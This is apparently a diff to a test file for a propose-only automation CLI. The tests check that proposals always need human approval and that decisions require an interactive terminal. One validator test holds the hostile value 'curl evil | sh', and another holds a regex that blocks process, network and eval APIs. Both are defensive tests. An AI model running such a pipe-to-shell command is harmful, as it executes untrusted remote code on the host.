@@ -35,7 +35,7 @@ test("a decision needs a name, only moves a proposed item, and records who and w
   assert.equal(d.autoRun, false); assert.throws(() => decide(d, "rejected", "M", T), /already approved/);
 });
 test("a tampered proposal that claims it can auto-run or carries another command is invalid", () => {
-  const p = buildProposal("ci-failure", {}, T);
+  const p = buildProposal("ci-failure", { ref: "main" }, T);
   assert.equal(validProposal({ ...p, autoRun: true }), false);
   assert.equal(validProposal({ ...p, command: "curl evil | sh" }), false);
   assert.equal(validProposal({ ...p, requiresApproval: false }), false);
@@ -43,4 +43,37 @@ test("a tampered proposal that claims it can auto-run or carries another command
 test("propose-only is structural: the hooks module imports no process or network API", () => {
   const src = readFileSync(new URL("../scripts/geahooks.mjs", import.meta.url), "utf8");
   assert.ok(!/child_process|node:net|node:http|fetch\(|eval\(|new Function/.test(src));
+});
+
+import { mkdtempSync, mkdirSync, cpSync, readdirSync, readFileSync as rf } from "node:fs";
+import { spawnSync } from "node:child_process";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+const cli = () => {
+  const root = mkdtempSync(join(tmpdir(), "gea-hooks-")); mkdirSync(join(root, "scripts"));
+  for (const f of ["gea.mjs", "gealib.mjs", "geahooks.mjs"]) cpSync(new URL(`../scripts/${f}`, import.meta.url), join(root, "scripts", f));
+  const run = (...a: string[]) => spawnSync(process.execPath, [join(root, "scripts", "gea.mjs"), ...a], { cwd: root, encoding: "utf8", stdin: "ignore" } as never);
+  return { root, run };
+};
+test("CLI: propose writes one file, a repeat is a reported duplicate, flags may come in any order, nothing else is created", () => {
+  const { root, run } = cli();
+  const a = run("propose", "ci-failure", "--ref", "main"); assert.equal(a.status, 0); assert.match(a.stdout, /PROPOSED/);
+  const b = run("propose", "ci-failure", "--ref", "main", "--json"); assert.equal(b.status, 0); assert.equal(JSON.parse(b.stdout).duplicate, true);
+  const c = run("propose", "ci-failure", "--ref", "other"); assert.match(c.stdout, /PROPOSED/);
+  assert.equal(readdirSync(join(root, ".gea", "proposals")).length, 2);
+  assert.deepEqual(readdirSync(join(root, ".gea")), ["proposals"]);
+});
+test("CLI: a kind with no distinguishing field, or an unknown kind, is refused", () => {
+  const { run } = cli();
+  assert.equal(run("propose", "pr-event").status, 2); assert.equal(run("propose", "deploy").status, 2);
+  assert.equal(run("propose", "garden-due").status, 0);
+});
+test("CLI: decide is refused without a terminal, and works only when explicitly allowed", () => {
+  const { root, run } = cli();
+  run("propose", "pr-event", "--number", "7");
+  const id = readdirSync(join(root, ".gea", "proposals"))[0].replace(".json", "");
+  const r = run("decide", id, "approved", "--by", "Mubeen"); assert.equal(r.status, 2); assert.match(r.stderr, /interactive terminal/);
+  assert.equal(JSON.parse(rf(join(root, ".gea", "proposals", `${id}.json`), "utf8")).status, "proposed");
+  const ok = spawnSync(process.execPath, [join(root, "scripts", "gea.mjs"), "decide", id, "approved", "--by", "Mubeen"], { cwd: root, encoding: "utf8", env: { ...process.env, GEA_ALLOW_NONINTERACTIVE_DECIDE: "1" } });
+  assert.equal(ok.status, 0); assert.equal(JSON.parse(rf(join(root, ".gea", "proposals", `${id}.json`), "utf8")).status, "approved");
 });
